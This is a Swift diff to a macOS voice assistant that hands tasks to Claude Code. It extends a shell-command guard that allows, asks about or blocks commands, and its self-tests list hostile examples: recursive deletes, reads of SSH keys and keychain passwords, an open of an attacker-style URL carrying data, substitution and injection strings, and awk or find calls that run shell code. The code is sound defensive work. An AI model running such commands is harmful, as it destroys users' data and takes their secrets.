@@ -43,7 +43,8 @@ final class Voice: @unchecked Sendable {
     var onProblem: @MainActor (String) -> Void = { _ in }
 
     // Everything below is touched on the main queue, except `request`, which the audio thread reads under `lock`.
-    private let engine = AVAudioEngine()
+    private var engine = AVAudioEngine()
+    private var changed: NSObjectProtocol?
     private let recognizer = SFSpeechRecognizer()
     private let lock = NSLock()
     private var request: SFSpeechAudioBufferRecognitionRequest?
@@ -71,10 +72,16 @@ final class Voice: @unchecked Sendable {
         guard on else { return } // touching the input node when idle could ask for the microphone
         on = false
         turn += 1
+        text = ""
         pause?.cancel()
         task?.cancel()
         task = nil
         setRequest(nil)
+        close()
+    }
+    private func close() {
+        if let changed { NotificationCenter.default.removeObserver(changed) }
+        changed = nil
         engine.inputNode.removeTap(onBus: 0)
         engine.stop()
     }
@@ -85,9 +92,10 @@ final class Voice: @unchecked Sendable {
         guard let recognizer, recognizer.isAvailable, recognizer.supportsOnDeviceRecognition else {
             return fail("Turn on Dictation in System Settings › Keyboard so I can understand you on this Mac")
         }
+        // A new engine each time: an old one remembers the microphone it was made with, and fails once that's gone.
+        engine = AVAudioEngine()
         let input = engine.inputNode, format = input.outputFormat(forBus: 0)
         guard format.sampleRate > 0 else { return fail("I can’t find a microphone") }
-        input.removeTap(onBus: 0)
         input.installTap(onBus: 0, bufferSize: 1024, format: format) { [weak self] buffer, _ in
             guard let self else { return }
             self.lock.withLock { self.request }?.append(buffer)
@@ -98,7 +106,15 @@ final class Voice: @unchecked Sendable {
             DispatchQueue.main.async { MainActor.assumeIsolated { self.onLevel(level) } }
         }
         do { engine.prepare(); try engine.start() } catch { return fail("The microphone didn’t start") }
-        listen()
+        // Headphones coming or going stop the engine. Carry on with whatever microphone there is now.
+        changed = NotificationCenter.default.addObserver(forName: .AVAudioEngineConfigurationChange, object: engine, queue: .main) { [weak self] _ in
+            DispatchQueue.main.asyncAfter(deadline: .now() + 0.4) {
+                guard let self, self.on, !self.engine.isRunning else { return }
+                self.close()
+                self.open()
+            }
+        }
+        text.isEmpty ? listen() : finish()
     }
     /// One recognition request per thing said, so a new sentence never carries the last one.
     private func listen() {
@@ -171,22 +187,48 @@ enum Guard {
         guard steps.filter({ ["mv", "cp"].contains($0.first) }).count < 2 else { return false }
         return steps.allSatisfy(fine)
     }
+    /// These tell a file's size, date or name, never what's in it, and can't change it.
+    private static let facts: Set = ["ls", "du", "stat", "wc", "basename", "dirname", "echo"]
+    /// Something to read. What isn't a full path could be a file in the current folder; a `word` can't be.
+    private static func readable(_ p: String, word: Bool = false) -> Bool {
+        if p.hasPrefix("/") || p.hasPrefix("~") { return named(p) }
+        return word || (!p.split(separator: "/").contains { $0.hasPrefix(".") } && !p.lowercased().hasPrefix("library") && !p.contains(where: "*?[".contains))
+    }
     private static func fine(_ words: [String]) -> Bool {
         guard let tool = words.first else { return false }
         let rest = Array(words.dropFirst()), paths = rest.filter { !$0.hasPrefix("-") }
         switch tool {
-        case "ls", "pwd", "cd", "mdfind", "mdls", "whoami", "uptime", "df", "du", "sw_vers", "cal", "echo", "which", "basename", "dirname", "file", "stat", "say", "system_profiler", "tr", "cut": return true
+        case "ls", "pwd", "mdfind", "mdls", "whoami", "uptime", "df", "du", "sw_vers", "cal", "echo", "which", "basename", "dirname", "stat", "system_profiler", "tr", "cut", "uname", "hostname", "id", "vm_stat", "sleep": return true
+        case "sysctl": return !rest.contains { $0.contains("=") || $0.hasPrefix("-w") || $0.hasPrefix("-f") }
+        case "ps": // E shows what programs keep to themselves
+            let columns: Set = ["pid", "ppid", "user", "comm", "ucomm", "command", "args", "rss", "vsz", "%cpu", "%mem", "pcpu", "pmem", "etime", "time", "state", "start", "lstart"]
+            return rest.allSatisfy { w in w.hasPrefix("-") ? !w.contains("E") : ["aux", "ax", "axo"].contains(w) || w.allSatisfy(\.isNumber) || w.split(separator: ",").allSatisfy { columns.contains($0.trimmingCharacters(in: ["="])) } }
+        case "xargs": let what = rest.first { $0 != "-0" }; return what.map(facts.contains) ?? false
+        case "diskutil": return ["list", "info"].contains(rest.first)
+        case "networksetup": return rest.first?.hasPrefix("-get") == true || rest.first?.hasPrefix("-list") == true
+        case "cd": return paths.allSatisfy { named($0) || full($0) == NSHomeDirectory() }
+        case "say", "file": return !rest.contains { a in ["-o", "--o", "-C", "--compile"].contains(where: a.hasPrefix) } // these write files
         case "cat", "head", "tail", "wc", "sort", "grep", "uniq", "jq":
             // Reading is fine; hidden and system files, and options that write, are not.
             if tool == "sort", rest.contains(where: { $0.hasPrefix("-o") || $0.hasPrefix("--o") || $0.hasPrefix("--compress") }) { return false }
             if tool == "uniq", paths.count > 1 { return false }
-            return paths.allSatisfy { !($0.hasPrefix("/") || $0.hasPrefix("~") || $0.hasPrefix(".")) || plain($0) }
-        case "date": return rest.allSatisfy { $0.hasPrefix("+") }
+            if tool == "grep", paths.count < 2, rest.contains(where: { $0.hasPrefix("--r") || $0.hasPrefix("--dere") || (!$0.hasPrefix("--") && $0.hasPrefix("-") && $0.lowercased().contains("r")) }) { return false } // all of the current folder
+            // The first thing grep gets is what to look for.
+            let word = tool == "grep" && !rest.contains { $0.hasPrefix("--") || ($0.hasPrefix("-") && $0.contains(where: "ef".contains)) }
+            return paths.enumerated().allSatisfy { readable($1, word: word && $0 == 0) }
+        case "awk": // no running things, writing, or picking its own files
+            return rest.allSatisfy { w in !["system", ">", "|", "getline", "ENVIRON", "ARG"].contains(where: w.contains) && (w.hasPrefix("-") ? w.hasPrefix("-F") : readable(w, word: w.contains("{"))) }
+        case "sed": // only picking out lines
+            return rest.count > 1 && rest[0] == "-n" && rest[1].wholeMatch(of: #/[0-9]+(,([0-9]+|\$))?p/#) != nil && rest.dropFirst(2).allSatisfy { readable($0) }
+        case "date": return rest.contains { $0.hasPrefix("-j") } || rest.allSatisfy { $0.hasPrefix("+") || $0.hasPrefix("-v") || $0 == "-u" } // -j never sets the clock
         case "defaults": return rest.first == "read"
         case "pmset": return rest.first == "-g"
-        case "find": return !rest.contains { a in ["-exec", "-ok", "-delete", "-fprint", "-fls"].contains(where: a.hasPrefix) }
+        case "find": return !rest.indices.contains { i in
+            if rest[i] == "-exec" { return i + 1 >= rest.count || !facts.contains(rest[i + 1]) }
+            return ["-exec", "-ok", "-delete", "-fprint", "-fls"].contains(where: rest[i].hasPrefix)
+        }
         case "open": return opens(rest)
-        case "mkdir", "touch": return !paths.isEmpty && paths.allSatisfy(plain) && rest.allSatisfy { !$0.hasPrefix("-") || $0 == "-p" }
+        case "mkdir", "touch": return !paths.isEmpty && paths.allSatisfy(named) && rest.allSatisfy { !$0.hasPrefix("-") || $0 == "-p" }
         case "mv", "cp": return moves(rest)
         case "osascript": return scripts(rest)
         default: return false
@@ -196,7 +238,7 @@ enum Guard {
     private static func moves(_ args: [String]) -> Bool {
         guard args.allSatisfy({ !$0.hasPrefix("-") || ["-n", "-v", "-r", "-R", "-p", "-a", "-rn", "-Rn", "-nv", "-vn"].contains($0) }) else { return false }
         var items = args.filter { !$0.hasPrefix("-") }
-        guard items.count > 1, let last = items.popLast(), plain(last) else { return false }
+        guard items.count > 1, let last = items.popLast(), plain(last), !last.contains(where: "*?[".contains) else { return false }
         let from = items.flatMap(expand), to = full(last)
         guard !from.isEmpty, from.allSatisfy(plain) else { return false }
         var folder: ObjCBool = false
@@ -206,6 +248,8 @@ enum Guard {
         let names = from.map { ($0 as NSString).lastPathComponent.lowercased() }
         return Set(names).count == names.count && names.allSatisfy { !FileManager.default.fileExists(atPath: to + "/" + $0) }
     }
+    /// A path as the shell will read it: ~/L*/x can mean ~/Library/x.
+    private static func named(_ path: String) -> Bool { let all = expand(path); return !all.isEmpty && all.allSatisfy(plain) }
     private static func expand(_ path: String) -> [String] {
         guard path.contains(where: "*?[".contains) else { return [full(path)] }
         var g = glob_t()
@@ -218,7 +262,7 @@ enum Guard {
         guard args.count >= 2, args.count % 2 == 0, stride(from: 0, to: args.count, by: 2).allSatisfy({ args[$0] == "-e" }) else { return false }
         let code = stride(from: 1, to: args.count, by: 2).map { args[$0].lowercased() }.joined(separator: "\n")
         return !["shell", "script", "delete", "remove", "empty", "erase", "send", "system events", "keystroke", "key code", "click", "javascript", "framework", "open for access", "write",
-                 "location", "restart", "shut down", "log out", "password", "dialog", "«", "|", "replacing", "run ", "eject", "buy", "system attribute", "clipboard"].contains(where: code.contains)
+                 "location", "restart", "shut down", "log out", "password", "dialog", "«", "|", "replacing", "run ", "eject", "buy", "system attribute", "clipboard", "trash", "saving no", "without saving"].contains(where: code.contains)
     }
     private static func opens(_ args: [String]) -> Bool {
         var i = 0, any = false
@@ -226,6 +270,8 @@ enum Guard {
             if args[i] == "-a" || args[i] == "-b" {
                 // An installed app by name; a path could point at anything.
                 guard i + 1 < args.count, !args[i + 1].contains("/") else { return false }
+                // Opening a file in a terminal runs it.
+                if args.count > 2, isHandsOff((args[i + 1].split(separator: ".").last ?? "").replacingOccurrences(of: "-", with: " ")) { return false }
                 i += 2
             } else if args[i] == "-R" { i += 1; continue } else {
                 guard safe(args[i]) else { return false }
@@ -267,10 +313,11 @@ enum Guard {
         let p = full(path)
         guard p.hasPrefix("/") else { return false }
         // Follow links, so a friendly-looking folder can't lead somewhere else.
-        let real = resolved(p), home = URL(filePath: NSHomeDirectory()).resolvingSymlinksInPath().path
-        let temp = URL(filePath: NSTemporaryDirectory()).resolvingSymlinksInPath().path
+        // Capitals make no difference on a Mac's disk.
+        let real = resolved(p).lowercased(), home = URL(filePath: NSHomeDirectory()).resolvingSymlinksInPath().path.lowercased()
+        let temp = URL(filePath: NSTemporaryDirectory()).resolvingSymlinksInPath().path.lowercased()
         guard real != home, [home, "/tmp", "/private/tmp", temp].contains(where: { real.hasPrefix($0 + "/") }) else { return false }
-        return !real.hasPrefix(home + "/Library/") && real != home + "/Library" && !real.split(separator: "/").contains { $0.hasPrefix(".") }
+        return !real.hasPrefix(home + "/library/") && real != home + "/library" && !real.split(separator: "/").contains { $0.hasPrefix(".") }
     }
     /// Splits a command into steps of simple words. Returns nil for anything that could redirect, expand or hide something.
     static func split(_ command: String) -> [[String]]? {
@@ -290,14 +337,15 @@ enum Guard {
                     word.append(all[i]); i += 1
                 } else { word.append(c) }
             } else if c == "'" || c == "\"" { quote = c; started = true }
-            else if c == "\\" { guard i < all.count, " ()&'".contains(all[i]) else { return nil }; word.append(all[i]); i += 1; started = true }
+            else if c == "\\" { guard i < all.count, " ()&';".contains(all[i]) else { return nil }; word.append(all[i]); i += 1; started = true }
             else if c == ";" { if !endStep() { return nil } }
             else if c == "|" || c == "&" {
                 let twice = i < all.count && all[i] == c
                 if c == "&" && !twice { return nil }
                 if twice { i += 1 }
                 if !endStep() { return nil }
-            } else if "<>(){}#!".contains(c) { return nil }
+            } else if c == "{", i < all.count, all[i] == "}" { word += "{}"; i += 1; started = true } // find's "each of these"
+            else if "<>(){}#".contains(c) { return nil }
             else if c == " " { endWord() }
             else { word.append(c); started = true }
         }
@@ -321,13 +369,15 @@ enum Guard {
                   "open 'https://www.youtube.com/results?search_query=cats'", "find ~ -name '*.pdf'", "find ~/Desktop -type f | wc -l", "ls ~/Desktop | head -5", "ls /nope 2>/dev/null", "open /Applications/Safari.app",
                   "mkdir -p ~/Documents/DotCheckTaxes", "cat \(t)/in/a.txt", "cd ~/Desktop && ls", "mv \(t)/in/a.txt \(t)/out/", "mv \(t)/in/a.txt \(t)/in/c.txt", "mkdir \(t)/new && mv \(t)/in/*.txt \(t)/new/",
                   "cp \(t)/in/a.txt \(t)/out/", "osascript -e 'set volume output volume 30'", "osascript -e 'tell application \"Music\" to playpause'", "osascript -e 'tell application \"Dia\" to get title of tabs of windows'",
-                  "osascript -e 'tell application \"Notes\" to make new note with properties {body:\"hi\"}'", "defaults read com.apple.dock"] { expect(c, .allow) }
+                  "osascript -e 'tell application \"Notes\" to make new note with properties {body:\"hi\"}'", "defaults read com.apple.dock", "say hello", "cd ~ && ls", "ls ~/Desktop | grep -i 'notes.*2026'", "cat \(t)/in/*.txt", "find ~/Desktop -maxdepth 1 ! -name '.*' | wc -l", "sysctl -n machdep.cpu.brand_string", "ps aux", "ps -axo rss=,comm= | sort -rn | head -5", "ps -p 123 -o etime=", "diskutil info /", "date -j -f '%Y-%m-%d' 2027-03-03 +%A", "date -v+3d",
+                  "find ~/Downloads -type f -exec du -k {} + | sort -rn | head -3", "find ~/Downloads -type f -exec stat -f %z {} \\;", "find ~ -name x -print0 | xargs -0 ls -t", "df -h / | awk 'NR==2 {print $4}'", "sed -n 1,5p \(t)/in/a.txt", "open -a Terminal", "file \(t)/in/a.txt"] { expect(c, .allow) }
         for c in ["rm x", "rm -rf ~/Desktop/x", "open ~; rm -rf ~", "ls | xargs rm", "ls $(whoami)", "ls `id`", "ls > x", "ls && rm x", "ls\nrm x", "ls & rm x", "find ~ -delete", "find . -exec rm {} +",
                   "open -a /tmp/x.app", "open /tmp/x.app", "open \(t)/in/run.command", "open /bin/ls", "open x-apple:foo", "open 'https://evil.example/?d=\(String(repeating: "x", count: 300))'", "open",
                   "mv \(t)/in/b.txt \(t)/out/", "mv \(t)/in/*.txt \(t)/out/", "cp \(t)/in/a.txt \(t)/in/b.txt", "cp -f \(t)/in/a.txt \(t)/q", "mv \(t)/in/a.txt \(t)/z && mv \(t)/in/b.txt \(t)/z",
                   "mv \(t)/in/a.txt \(t)/sneaky/", "touch ~/.zshrc", "mkdir ~/Library/LaunchAgents/x", "mv \(t)/in/a.txt /etc/x", "cat ~/.zshrc", "cat ~/Library/x", "sort -o \(t)/in/a.txt x", "touch \(t)/../../../etc/x",
                   "osascript -e 'do shell script \"rm x\"'", "osascript -e 'tell application \"Finder\" to delete file 1'", "osascript -e 'tell application \"Mail\" to send m'", "osascript x.scpt",
-                  "osascript -e 'tell application \"System Events\" to keystroke \"x\"'", "osascript -e 'beep' x", "curl https://x.y", "python3 -c 1", "sh x", "brew install x", "kill 1", "date 010100002030", "ls 'a", "defaults write x y z"] { expect(c, .ask) }
+                  "osascript -e 'tell application \"System Events\" to keystroke \"x\"'", "osascript -e 'beep' x", "curl https://x.y", "python3 -c 1", "sh x", "brew install x", "kill 1", "date 010100002030", "ls 'a", "defaults write x y z", "say -o \(t)/in/a.txt hi", "file -C -m x", "cd ~/Library/Messages && cat chat.db", "cd ~ && cat Library/x", "cat Documents/../.zshrc", "cat Documents/.env", "cat ~/L*/x", "cat ~/library/x", "cp \(t)/in/a.txt ~/L*/", "cd ~/L*", "touch ~/L*/x", "cd ~ && grep -r token *", "cd ~ && grep -r token", "cat *", "! rm x", "sysctl -w kern.x=1", "ps eww", "ps -E", "find ~ -name x -exec cat {} +", "find ~ -exec sh -c x {} \\;", "find ~ | xargs", "find ~ | xargs cat", "awk '{print > \"x\"}'", "awk 'BEGIN{system(\"rm x\")}'", "awk '{print}' ~/.zshrc", "sed -i x y", "sed -n 'w x' y", "sed -n 1p ~/.zshrc", "date 0101000027", "date -r 1 0101000027", "echo {a,b}", "diskutil eraseDisk x y z", "networksetup -setairportpower en0 off",
+                  "open -a Terminal \(t)/in/a.txt", "open -b com.googlecode.iterm2 \(t)/in/a.txt", "osascript -e 'tell application \"Finder\" to move file 1 to trash'", "osascript -e 'tell application \"TextEdit\" to close every document saving no'"] { expect(c, .ask) }
         for c in ["sudo ls", "cat ~/.ssh/id_rsa", "ls;sudo -s", "security find-generic-password -w x"] { expect(c, .never) }
         func file(_ tool: String, _ p: String, _ v: Verdict) { must(verdict(tool, ["file_path": p]) == v, "\(tool) \(p) should be \(v)") }
         file("Read", "/Users/x/.aws/credentials", .never); file("Read", "\(t)/in/a.txt", .allow); file("Read", NSHomeDirectory() + "/.zshrc", .ask); file("Read", "/etc/hosts", .ask)
@@ -335,6 +385,10 @@ enum Guard {
 
         must(Shortcut.target("Open my Downloads folder.") == .folder("downloads") && Shortcut.target("please open Safari") == .named("safari"), "shortcuts")
         must(Shortcut.target("open Safari and search for cats") == nil && Shortcut.target("what's open") == nil, "shortcuts")
+        let apps = [["google chrome"], ["system settings"], ["notes"], ["android studio"], ["visual studio code"], ["code url handler"]]
+        must(Shortcut.part("chrome", of: apps) == 0 && Shortcut.part("settings", of: apps) == 1 && Shortcut.part("studio", of: apps) == 3 && Shortcut.part("code", of: apps) == 4 && Shortcut.part("s", of: apps) == nil && Shortcut.part("chrome", of: apps + [["other chrome"]]) == nil && Shortcut.part("the report", of: apps) == nil, "part of a name")
+        let reply = #"{"response":{"response":{"models":[{"value":"default"},{"value":"old","overflow":true},{"value":"new","displayName":"New 2","description":"Fast"}]}}}"#
+        must(Connections.claudeModels(reply).map(\.id) == ["new", "old"] && Connections.claudeModels(reply)[0].name == "New 2" && Connections.claudeModels("x").isEmpty, "Claude's models")
         checkScreen()
         print("All checks passed")
     }
@@ -343,6 +397,23 @@ enum Guard {
 /// Opens everyday folders and apps instantly, without a round trip to Claude.
 enum Shortcut {
     enum Target: Equatable { case folder(String), named(String) }
+    /// The folders everyone has, wherever this Mac keeps them and whatever it calls them.
+    private static var folders: [URL] {
+        let kinds: [FileManager.SearchPathDirectory] = [.downloadsDirectory, .desktopDirectory, .documentDirectory, .picturesDirectory, .moviesDirectory, .musicDirectory]
+        return kinds.compactMap { FileManager.default.urls(for: $0, in: .userDomainMask).first } + FileManager.default.urls(for: .applicationDirectory, in: .localDomainMask)
+    }
+    private static func names(_ url: URL) -> [String] { [url.deletingPathExtension().lastPathComponent, (FileManager.default.displayName(atPath: url.path) as NSString).deletingPathExtension].map { $0.lowercased() } }
+    private static var apps: [URL] {
+        let files = FileManager.default, places = files.urls(for: .allApplicationsDirectory, in: .allDomainsMask)
+        let installed: [URL] = places.flatMap { place -> [URL] in (try? files.contentsOfDirectory(at: place, includingPropertiesForKeys: nil)) ?? [] }.filter { $0.pathExtension == "app" }
+        let running: [URL] = NSWorkspace.shared.runningApplications.filter { $0.activationPolicy == .regular }.compactMap(\.bundleURL)
+        return installed + running
+    }
+    /// People leave off the start of a name: “Chrome”, “Settings”. Good enough only if a single app fits.
+    static func part(_ said: String, of all: [[String]]) -> Int? {
+        let fits = all.indices.filter { i in all[i].contains { $0.hasSuffix(" " + said) } }
+        return Set(fits.map { all[$0] }).count == 1 ? fits.first : nil
+    }
     static func target(_ said: String) -> Target? {
         let text = said.lowercased().trimmingCharacters(in: .punctuationCharacters.union(.whitespaces))
         guard let m = text.wholeMatch(of: #/(?:please |can you |could you |hey )*(?:open|launch|start)(?: up)?(?: my| the)? (.+?)( folder| app)?(?: please| for me)?/#) else { return nil }
@@ -352,28 +423,21 @@ enum Shortcut {
     }
     @MainActor static func run(_ said: String) -> String? {
         guard let target = target(said) else { return nil }
-        let home = URL.homeDirectory
-        let folders = ["downloads": home.appending(path: "Downloads"), "desktop": home.appending(path: "Desktop"), "documents": home.appending(path: "Documents"),
-                       "pictures": home.appending(path: "Pictures"), "movies": home.appending(path: "Movies"), "music": home.appending(path: "Music"),
-                       "home": home, "applications": URL(filePath: "/Applications")]
-        switch target {
-        case .folder(let name):
-            guard let url = folders[name], NSWorkspace.shared.open(url) else { return nil }
+        func folder(_ name: String) -> String? {
+            guard let url = name == "home" ? URL.homeDirectory : folders.first(where: { names($0).contains(name) }), NSWorkspace.shared.open(url) else { return nil }
             return "Opened \(name.capitalized)"
-        case .named("browser"):
-            guard let url = URL(string: "https://example.com"), let app = NSWorkspace.shared.urlForApplication(toOpen: url) else { return nil }
+        }
+        func open(_ app: URL) -> String {
             NSWorkspace.shared.openApplication(at: app, configuration: .init())
-            return "Opened \(app.deletingPathExtension().lastPathComponent)"
+            return "Opened \((FileManager.default.displayName(atPath: app.path) as NSString).deletingPathExtension)"
+        }
+        switch target {
+        case .folder(let name): return folder(name)
+        case .named("browser"): return URL(string: "https://example.com").flatMap(NSWorkspace.shared.urlForApplication(toOpen:)).map(open)
         case .named(let name):
-            if name != "music", let url = folders[name], NSWorkspace.shared.open(url) { return "Opened \(name.capitalized)" }
-            let wanted = ["settings": "system settings", "chrome": "google chrome", "vs code": "visual studio code"][name] ?? name
-            let places = ["/Applications", "/System/Applications", "/System/Applications/Utilities", "/Applications/Utilities", home.path + "/Applications", "/System/Library/CoreServices"]
-            for place in places {
-                guard let app = try? FileManager.default.contentsOfDirectory(atPath: place).first(where: { $0.lowercased() == wanted + ".app" }) else { continue }
-                NSWorkspace.shared.openApplication(at: URL(filePath: place).appending(path: app), configuration: .init())
-                return "Opened \(app.dropLast(4))"
-            }
-            return nil
+            let all = apps, called = all.map(names)
+            if let i = called.firstIndex(where: { $0.contains(name) }) { return open(all[i]) }
+            return folder(name) ?? part(name, of: called).map { open(all[$0]) }
         }
     }
 }
@@ -384,8 +448,12 @@ enum Shortcut {
 /// Every command it wants to run comes back here first.
 struct Claude {
     struct Failure: Error { let message: String }
-    static var path: String? { ["/opt/homebrew/bin/claude", "/usr/local/bin/claude", NSHomeDirectory() + "/.local/bin/claude"]
-        .first { FileManager.default.isExecutableFile(atPath: $0) } }
+    static var path: String? { Shell.find("claude") }
+    /// Some of its messages are for people in a Terminal.
+    static func plain(_ problem: String) -> String {
+        let p = problem.lowercased()
+        return ["/login", "not logged in", "invalid api key", "authentication_error", "oauth token"].contains(where: p.contains) ? "Claude needs you to sign in again. Open Model in my menu" : String(problem.prefix(200))
+    }
 
     var name: String
     var model: String
@@ -402,9 +470,9 @@ struct Claude {
         small transcription mistakes and look for the closest real file, folder or app name before giving up.
         Do what they ask using your tools rather than explaining how.
         Carry on where the user is. Each request starts with a note about the app and page in front of them. If the task belongs there, such as \
-        drafting an email with Gmail open, do it there: look, then click and type. Don't open a new tab, window, link or app for something the \
+        drafting an email with their mail open, do it there: look, then click and type. Don't open a new tab, window, link or app for something the \
         current page can do, unless they ask for one. If screen access is off and the task needs it, say so instead of opening something else.
-        For everything else use commands: `open` for folders, files, apps and websites, `mdfind` to find things (try it before `find`, which is slow), \
+        For everything else use commands: `open` for folders, files, apps and websites, `mdfind` to find things (try it before `find`; give `find` a likely folder such as Desktop, Documents or Downloads, never the whole home folder, where cloud files can hang it), \
         and `osascript` for apps that aren't in front. Run one simple command per call, without chaining, and give each a short plain description, \
         because the user may see it. Use full paths. Don't ask for permission in words: just do it, and the app stops you when something needs their OK. \
         To delete something, move it to the Trash. If the user declines a step, stop and don't work around it.
@@ -419,35 +487,57 @@ struct Claude {
         """
     }
 
-    @MainActor func run(_ text: String) async throws -> String {
-        guard let path = Self.path else { throw Failure(message: "Claude Code isn’t installed on this Mac") }
-        let p = Process(), input = Pipe(), output = Pipe()
-        p.executableURL = URL(fileURLWithPath: path)
-        p.arguments = ["-p", "--model", model, "--tools", "Bash,Read,Write,Edit,WebSearch", "--setting-sources", "", "--strict-mcp-config",
-                       "--mcp-config", #"{"mcpServers":{"screen":{"type":"sdk","name":"screen"}}}"#,
-                       "--input-format", "stream-json", "--output-format", "stream-json", "--verbose",
-                       "--permission-mode", "default", "--permission-prompt-tool", "stdio",
-                       "--disallowedTools", "Bash(sudo *)", "Read(~/.ssh/**)", "Read(~/.aws/**)", "Read(~/.gnupg/**)", "Read(~/Library/Keychains/**)",
-                       "--system-prompt", Self.brief(name)] + (session.map { ["--resume", $0] } ?? [])
-        // Sessions are stored per folder, so --resume needs the same one each time.
-        let home = URL.applicationSupportDirectory.appending(path: "Dot")
-        try FileManager.default.createDirectory(at: home, withIntermediateDirectories: true)
-        p.currentDirectoryURL = home
-        p.standardInput = input
-        p.standardOutput = output
-        p.standardError = FileHandle.nullDevice
+    /// One run of Claude Code, from start to its answer.
+    private struct Line {
+        let process = Process(), input = Pipe(), output = Pipe(), arguments: [String], began = Date.now
+
+        init(_ arguments: [String]) throws {
+            self.arguments = arguments
+            guard let path = Claude.path else { throw Failure(message: "Claude Code isn’t installed. Open Model in my menu to set it up") }
+            process.executableURL = URL(fileURLWithPath: path)
+            process.arguments = arguments
+            // Sessions are stored per folder, so --resume needs the same one each time.
+            let home = URL.applicationSupportDirectory.appending(path: "Dot")
+            try FileManager.default.createDirectory(at: home, withIntermediateDirectories: true)
+            process.currentDirectoryURL = home
+            // From the Dock, Fen itself gets an environment that finds almost nothing. A command that's stuck is given up on after a minute.
+            process.environment = Shell.environment(beside: path).merging(["BASH_DEFAULT_TIMEOUT_MS": "60000", "BASH_MAX_TIMEOUT_MS": "60000", "CLAUDE_CODE_DISABLE_BACKGROUND_TASKS": "1"]) { $1 }
+            process.standardInput = input
+            process.standardOutput = output
+            process.standardError = FileHandle.nullDevice
+            try process.run()
+            try send(["type": "control_request", "request_id": "start", "request": ["subtype": "initialize", "sdkMcpServers": ["screen"]]])
+        }
         func send(_ message: [String: Any]) throws {
             try input.fileHandleForWriting.write(contentsOf: JSONSerialization.data(withJSONObject: message) + Data("\n".utf8))
         }
+    }
+    private static func arguments(_ name: String, _ model: String, _ session: String?) -> [String] {
+        ["-p", "--model", model, "--tools", "Bash,Read,Write,Edit,WebSearch", "--setting-sources", "", "--strict-mcp-config",
+         "--mcp-config", #"{"mcpServers":{"screen":{"type":"sdk","name":"screen"}}}"#,
+         "--input-format", "stream-json", "--output-format", "stream-json", "--verbose",
+         "--permission-mode", "default", "--permission-prompt-tool", "stdio",
+         "--disallowedTools", "Bash(sudo *)", "Read(~/.ssh/**)", "Read(~/.aws/**)", "Read(~/.gnupg/**)", "Read(~/Library/Keychains/**)",
+         "--system-prompt", brief(name)] + (session.map { ["--resume", $0] } ?? [])
+    }
+    /// Started while the user is still talking, which saves about half a second. Nothing is sent until there's a request.
+    @MainActor private static var spare: Line?
+    @MainActor static func warm(name: String, model: String, session: String?) { cool(); spare = try? Line(arguments(name, model, session)) }
+    @MainActor static func cool() { if let p = spare?.process, p.isRunning { p.terminate() }; spare = nil }
+
+    @MainActor func run(_ text: String) async throws -> String {
+        let arguments = Self.arguments(name, model, session)
+        // Left waiting too long, Claude Code gives up on the screen tools, so only a recent one will do.
+        if let s = Self.spare, s.arguments != arguments || !s.process.isRunning || Date.now.timeIntervalSince(s.began) > 20 { Self.cool() }
+        try Task.checkCancellation()
+        let line = try Self.spare ?? Line(arguments), p = line.process
+        Self.spare = nil
         return try await withTaskCancellationHandler {
-            try Task.checkCancellation()
-            try p.run()
             defer { if p.isRunning { p.terminate() } }
-            try send(["type": "control_request", "request_id": "start", "request": ["subtype": "initialize", "sdkMcpServers": ["screen"]]])
             let note = await hands.whereabouts()
-            try send(["type": "user", "message": ["role": "user", "content": "(\(note))\n\n" + text]])
-            for try await line in output.fileHandleForReading.bytes.lines {
-                guard let m = try? JSONSerialization.jsonObject(with: Data(line.utf8)) as? [String: Any] else { continue }
+            try line.send(["type": "user", "message": ["role": "user", "content": "(\(note))\n\n" + text]])
+            for try await said in line.output.fileHandleForReading.bytes.lines {
+                guard let m = try? JSONSerialization.jsonObject(with: Data(said.utf8)) as? [String: Any] else { continue }
                 if let id = m["session_id"] as? String { onSession(id) }
                 switch m["type"] as? String {
                 case "control_request":
@@ -455,7 +545,7 @@ struct Claude {
                     if ask["subtype"] as? String == "mcp_message", let rpc = ask["message"] as? [String: Any] {
                         let result = await answer(rpc)
                         try Task.checkCancellation()
-                        try send(["type": "control_response", "response": ["subtype": "success", "request_id": id,
+                        try line.send(["type": "control_response", "response": ["subtype": "success", "request_id": id,
                                   "response": ["mcp_response": ["jsonrpc": "2.0", "id": rpc["id"] ?? 0, "result": result]]]])
                         continue
                     }
@@ -470,11 +560,11 @@ struct Claude {
                     }
                     try Task.checkCancellation()
                     if yes, !tool.hasPrefix("mcp__") { onStep(title) }
-                    try send(["type": "control_response", "response": ["subtype": "success", "request_id": id,
+                    try line.send(["type": "control_response", "response": ["subtype": "success", "request_id": id,
                               "response": yes ? ["behavior": "allow", "updatedInput": args] : ["behavior": "deny", "message": why]]])
                 case "result":
                     let reply = (m["result"] as? String ?? "").trimmingCharacters(in: .whitespacesAndNewlines)
-                    if m["is_error"] as? Bool == true { throw Failure(message: reply.isEmpty ? "Claude couldn’t finish that" : reply) }
+                    if m["is_error"] as? Bool == true { throw Failure(message: reply.isEmpty ? "Claude couldn’t finish that" : Self.plain(reply)) }
                     return reply.isEmpty ? "Done" : reply
                 default: continue
                 }
@@ -514,12 +604,31 @@ struct Claude {
     }
 }
 
+// MARK: - The keys that call it
+
+enum Keys: String, CaseIterable {
+    case control = "⌃ Space", option = "⌥ Space", both = "⌃⌥ Space"
+    var modifiers: Int { switch self { case .control: controlKey; case .option: optionKey; case .both: controlKey | optionKey } }
+    var spoken: String { switch self { case .control: "Control and Space"; case .option: "Option and Space"; case .both: "Control, Option and Space" } }
+
+    /// The user's choice, or else the first that macOS doesn't use itself.
+    static func load() -> Keys { UserDefaults.standard.string(forKey: "keys").flatMap(Keys.init) ?? allCases.first { !$0.taken } ?? .control }
+    /// With more than one keyboard language, macOS switches between them with ⌃ Space, and Fen would never hear it.
+    private var taken: Bool {
+        let kind = [kTISPropertyInputSourceCategory as String: kTISCategoryKeyboardInputSource as Any, kTISPropertyInputSourceIsSelectCapable as String: true] as CFDictionary
+        guard let languages = TISCreateInputSourceList(kind, false)?.takeRetainedValue() as? [TISInputSource], languages.count > 1 else { return false }
+        var all: Unmanaged<CFArray>?
+        guard CopySymbolicHotKeys(&all) == noErr, let used = all?.takeRetainedValue() as? [[String: Any]] else { return false }
+        return used.contains { ($0[kHISymbolicHotKeyEnabled as String] as? Bool) == true && ($0[kHISymbolicHotKeyCode as String] as? Int) == kVK_Space && ($0[kHISymbolicHotKeyModifiers as String] as? Int) == modifiers }
+    }
+}
+
 // MARK: - Assistant
 
 enum Phase: Equatable { case rest, listening, working, reply, ask }
 
 @MainActor @Observable final class Assistant {
-    struct Ask { let title: String, detail: String, answer: (Bool) -> Void }
